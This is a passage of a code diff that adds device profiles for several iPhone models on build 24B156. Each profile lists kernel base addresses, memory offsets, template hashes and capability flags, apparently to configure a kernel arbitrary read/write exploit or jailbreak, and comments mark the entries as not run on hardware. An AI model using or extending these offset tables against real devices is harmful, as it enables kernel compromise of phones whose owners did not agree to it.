+            "9c04e4cff00cd8635cbf1cb25544193eb613a52d53461d7d3206fe166ff65cfe",
+        .zeroMapCount = 1,
+    },
+    {
+        // iPhone 16 Plus (iphone17,4) / 24B156 — exact kernelcache d73e3691...; target profile addresses from
+        // target_profile.py on that kernel. Carrier/template geometry follows iphone17,2-24B156.
+        // Not run on hardware.
+        .identifier = "iphone17,4-24B156",
+        .machine = "iPhone17,4",
+        .build = "24B156",
+        .capabilities = KRWCapabilityBootKCRead | KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO | KRWCapabilityExactRelayRestore |
+            KRWCapabilityArbitraryMappedRead | KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO | KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving | KRWCapabilityNoTargetZero |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffff00700c000ULL,
+        .imageSize = 0x49e4000ULL,
+        .traceRingBase = 0xfffffff00b9a9690ULL,
+        .traceRingCounter = 0xfffffff00b9c1690ULL,
+        .scratchBase = 0xfffffff00b9be690ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffff00ab90000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffff00b754128ULL,
+        .hostVMInfo64DataBase = 0xfffffff00b842030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffff00b754218ULL,
+        .bulkReadDataBase = 0xfffffff00b8422ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffff00b754150ULL,
+        .bulkReadAckDataBase = 0xfffffff00b8421d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0x0,
+        .readSinkLowPlane = 235,
+        .readSinkHighPlane = 236,
+        .hwxCPUSubtype = 9,
+        .readTemplate = "read_s9_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "87ded250e2962d0ca0831c8c9eb0a189481e6522b9f509feba7fcc4625a0ad91",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 91,
+        .writeHighPlane = 92,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_s9_template",
+        .zeroTemplateSize = 65536,
+        .zeroTemplateSHA256 =
+            "9c04e4cff00cd8635cbf1cb25544193eb613a52d53461d7d3206fe166ff65cfe",
+        .zeroMapCount = 1,
+    },
+    {
+        // iPhone 16 (iphone17,3) / 24B156 — exact kernelcache e5aa9875...; target profile addresses from
+        // target_profile.py on that kernel. Carrier/template geometry follows iphone17,2-24B156.
+        // Not run on hardware.
+        .identifier = "iphone17,3-24B156",
+        .machine = "iPhone17,3",
+        .build = "24B156",
+        .capabilities = KRWCapabilityBootKCRead | KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO | KRWCapabilityExactRelayRestore |
+            KRWCapabilityArbitraryMappedRead | KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO | KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving | KRWCapabilityNoTargetZero |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffff00700c000ULL,
+        .imageSize = 0x4a60000ULL,
+        .traceRingBase = 0xfffffff00ba25a10ULL,
+        .traceRingCounter = 0xfffffff00ba3da10ULL,
+        .scratchBase = 0xfffffff00ba3aa10ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffff00ac08000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffff00b7d0128ULL,
+        .hostVMInfo64DataBase = 0xfffffff00b8be030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffff00b7d0218ULL,
+        .bulkReadDataBase = 0xfffffff00b8be2ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffff00b7d0150ULL,
+        .bulkReadAckDataBase = 0xfffffff00b8be1d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0x0,
+        .readSinkLowPlane = 235,
+        .readSinkHighPlane = 236,
+        .hwxCPUSubtype = 9,
+        .readTemplate = "read_s9_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "87ded250e2962d0ca0831c8c9eb0a189481e6522b9f509feba7fcc4625a0ad91",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 91,
+        .writeHighPlane = 92,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_s9_template",
+        .zeroTemplateSize = 65536,
+        .zeroTemplateSHA256 =
+            "9c04e4cff00cd8635cbf1cb25544193eb613a52d53461d7d3206fe166ff65cfe",
+        .zeroMapCount = 1,
+    },
+    {
+        // iPhone 16e (iphone17,5) / 24B156 — exact kernelcache de8b6ffd...; target profile addresses from
+        // target_profile.py on that kernel. Carrier/template geometry follows iphone17,5-24A446.
+        // Not run on hardware.
+        .identifier = "iphone17,5-24B156",
+        .machine = "iPhone17,5",
+        .build = "24B156",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffff00700c000ULL,
+        .imageSize = 0x49f0000ULL,
+        .traceRingBase = 0xfffffff00b9b5a90ULL,
+        .traceRingCounter = 0xfffffff00b9cda90ULL,
+        .scratchBase = 0xfffffff00b9b1000ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffff00aba4000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffff00b760128ULL,
+        .hostVMInfo64DataBase = 0xfffffff00b84e030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffff00b760218ULL,
+        .bulkReadDataBase = 0xfffffff00b84e2ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffff00b760150ULL,
+        .bulkReadAckDataBase = 0xfffffff00b84e1d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0x2710,
+        .readSinkLowPlane = 237,
+        .readSinkHighPlane = 238,
+        .hwxCPUSubtype = 9,
+        .readTemplate = "read_s9_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "87ded250e2962d0ca0831c8c9eb0a189481e6522b9f509feba7fcc4625a0ad91",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 93,
+        .writeHighPlane = 94,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_s9_h18",
+        .zeroTemplateSize = 81920,
+        .zeroTemplateSHA256 =
+            "f47201b1cd41ebaa054c83a67688a7b49670194b7fd34c2721673653a415dd6f",
+        .zeroMapCount = 2,
+    },
+    {
+        // iPhone 17e (iphone18,5) / 24B156 — exact kernelcache 3ffe1db1...; target profile addresses from
+        // target_profile.py on that kernel. Carrier/template geometry follows iphone18,5-24A446.
+        // Not run on hardware.
+        .identifier = "iphone18,5-24B156",
+        .machine = "iPhone18,5",
+        .build = "24B156",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffe000700c000ULL,
+        .imageSize = 0x4b4c000ULL,
+        .traceRingBase = 0xfffffe000bb13280ULL,
+        .traceRingCounter = 0xfffffe000bb2b280ULL,
+        .scratchBase = 0xfffffe000bb28280ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffe000acc4000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffe000b8a4128ULL,
+        .hostVMInfo64DataBase = 0xfffffe000b9a5030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffe000b8a4218ULL,
+        .bulkReadDataBase = 0xfffffe000b9a52ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffe000b8a4150ULL,
+        .bulkReadAckDataBase = 0xfffffe000b9a51d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0x2710,
+        .readSinkLowPlane = 237,
+        .readSinkHighPlane = 238,
+        .hwxCPUSubtype = 10,
+        .readTemplate = "read_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "40105d616b233d7cc629b5ab58f213d419ae00c2840d3d5771ce337b08cb1e24",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 93,
+        .writeHighPlane = 94,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_h18_template",
+        .zeroTemplateSize = 81920,
+        .zeroTemplateSHA256 =
+            "c12e9328a4a7a0c16a402ad9a9706ba77c3a480853ebaab8f4db116c8747b83d",
+        .zeroMapCount = 2,
+    },
+    {
+        // iPhone 18 Pro (iphone19,2) / 24B156 — exact kernelcache 61c13ee6...; target profile addresses from
+        // target_profile.py on that kernel. Carrier/template geometry follows iphone19,2-24A446.
+        // Not run on hardware.
+        .identifier = "iphone19,2-24B156",
+        .machine = "iPhone19,2",
+        .build = "24B156",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffe000700c000ULL,
+        .imageSize = 0x4a38000ULL,
+        .traceRingBase = 0xfffffe000b9feb38ULL,
+        .traceRingCounter = 0xfffffe000ba16b38ULL,
+        .scratchBase = 0xfffffe000ba41000ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffe000abcc000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffe000b798128ULL,
+        .hostVMInfo64DataBase = 0xfffffe000b899030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffe000b798218ULL,
+        .bulkReadDataBase = 0xfffffe000b8992ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffe000b798150ULL,
+        .bulkReadAckDataBase = 0xfffffe000b8991d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0x2710,
+        .readSinkLowPlane = 237,
+        .readSinkHighPlane = 238,
+        .hwxCPUSubtype = 11,
+        .readTemplate = "read_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "40105d616b233d7cc629b5ab58f213d419ae00c2840d3d5771ce337b08cb1e24",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 93,
+        .writeHighPlane = 94,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_h18_template",
+        .zeroTemplateSize = 81920,
+        .zeroTemplateSHA256 =
+            "c12e9328a4a7a0c16a402ad9a9706ba77c3a480853ebaab8f4db116c8747b83d",
+        .zeroMapCount = 2,
+    },
+    {
+        // iPhone 18 Pro Max (US) (iphone19,3) / 24B156 — exact kernelcache 61c13ee6...; target profile addresses from
+        // target_profile.py on that kernel. Carrier/template geometry follows iphone19,2-24A446.
+        // Not run on hardware.
+        .identifier = "iphone19,3-24B156",
+        .machine = "iPhone19,3",
+        .build = "24B156",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffe000700c000ULL,
+        .imageSize = 0x4a38000ULL,
+        .traceRingBase = 0xfffffe000b9feb38ULL,
+        .traceRingCounter = 0xfffffe000ba16b38ULL,
+        .scratchBase = 0xfffffe000ba41000ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffe000abcc000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffe000b798128ULL,
+        .hostVMInfo64DataBase = 0xfffffe000b899030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffe000b798218ULL,
+        .bulkReadDataBase = 0xfffffe000b8992ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffe000b798150ULL,
+        .bulkReadAckDataBase = 0xfffffe000b8991d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0x2710,
+        .readSinkLowPlane = 237,
+        .readSinkHighPlane = 238,
+        .hwxCPUSubtype = 11,
+        .readTemplate = "read_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "40105d616b233d7cc629b5ab58f213d419ae00c2840d3d5771ce337b08cb1e24",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 93,
+        .writeHighPlane = 94,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_h18_template",
+        .zeroTemplateSize = 81920,
+        .zeroTemplateSHA256 =
+            "c12e9328a4a7a0c16a402ad9a9706ba77c3a480853ebaab8f4db116c8747b83d",
+        .zeroMapCount = 2,
+    },
+    {
+        // iPhone 18 Pro Max (iphone19,7) / 24B156 — exact kernelcache 61c13ee6...; target profile addresses from
+        // target_profile.py on that kernel. Carrier/template geometry follows iphone19,2-24A446.
+        // Not run on hardware.
+        .identifier = "iphone19,7-24B156",
+        .machine = "iPhone19,7",
+        .build = "24B156",
+        .capabilities = KRWCapabilityBootKCRead |
+            KRWCapabilityBootKCWrite |
+            KRWCapabilityUnalignedBufferIO |
+            KRWCapabilityExactRelayRestore |
+            KRWCapabilityTransientZeroWrite |
+            KRWCapabilityArbitraryMappedRead |
+            KRWCapabilityArbitraryMappedWrite |
+            KRWCapabilityCrossQwordIO |
+            KRWCapabilityCrossPageIO |
+            KRWCapabilityNeighborPreserving |
+            KRWCapabilityPersistentLifecycle,
+        .staticKernelBase = 0xfffffe000700c000ULL,
+        .imageSize = 0x4a38000ULL,
+        .traceRingBase = 0xfffffe000b9feb38ULL,
+        .traceRingCounter = 0xfffffe000ba16b38ULL,
+        .scratchBase = 0xfffffe000ba41000ULL,
+        .scratchSize = 0x3000ULL,
+        .textExecBase = 0xfffffe000abcc000ULL,
+        .textExecProbeSize = 0x100000ULL,
+        .hostVMInfo64ControlBase = 0xfffffe000b798128ULL,
+        .hostVMInfo64DataBase = 0xfffffe000b899030ULL,
+        .hostVMInfo64Size = 0x1a0,
+        .bulkReadControlBase = 0xfffffe000b798218ULL,
+        .bulkReadDataBase = 0xfffffe000b8992ccULL,
+        .bulkReadFlavor = 3,
+        .bulkReadCount = 4,
+        .bulkReadAckControlBase = 0xfffffe000b798150ULL,
+        .bulkReadAckDataBase = 0xfffffe000b8991d0ULL,
+        .bulkReadAckFlavor = 5,
+        .bulkReadAckCount = 12,
+        .readPostObjectLinkOffset = 0x2710,
+        .readSinkLowPlane = 237,
+        .readSinkHighPlane = 238,
+        .hwxCPUSubtype = 11,
+        .readTemplate = "read_template",
+        .readTemplateSize = 65536,
+        .readTemplateSHA256 =
+            "40105d616b233d7cc629b5ab58f213d419ae00c2840d3d5771ce337b08cb1e24",
+        .writeTemplate = "write_max_template",
+        .writeTemplateSize = 81920,
+        .writeTemplateSHA256 =
+            "e42142a4703dc6f575eda8ce3b3044a77a4b35b51b22a731455c3585d188e280",
+        .writeLowPlane = 93,
+        .writeHighPlane = 94,
+        .exactBindVectorOffset = 0x160,
+        .exactWriteTemplate = "write_exact6_template",
+        .exactWriteTemplateSize = 81920,
+        .exactWriteTemplateSHA256 =
+            "8c176a4379c7c7ad30558ba5452c3f1f573f7b3bb430ddff48ae14a08cc8b636",
+        .zeroTemplate = "zero_h18_template",
+        .zeroTemplateSize = 81920,
+        .zeroTemplateSHA256 =
+            "c12e9328a4a7a0c16a402ad9a9706ba77c3a480853ebaab8f4db116c8747b83d",
+        .zeroMapCount = 2,
+    },
+
 };
 
 const KRWTargetProfile *KRWTargetProfileFind(NSString *machine,
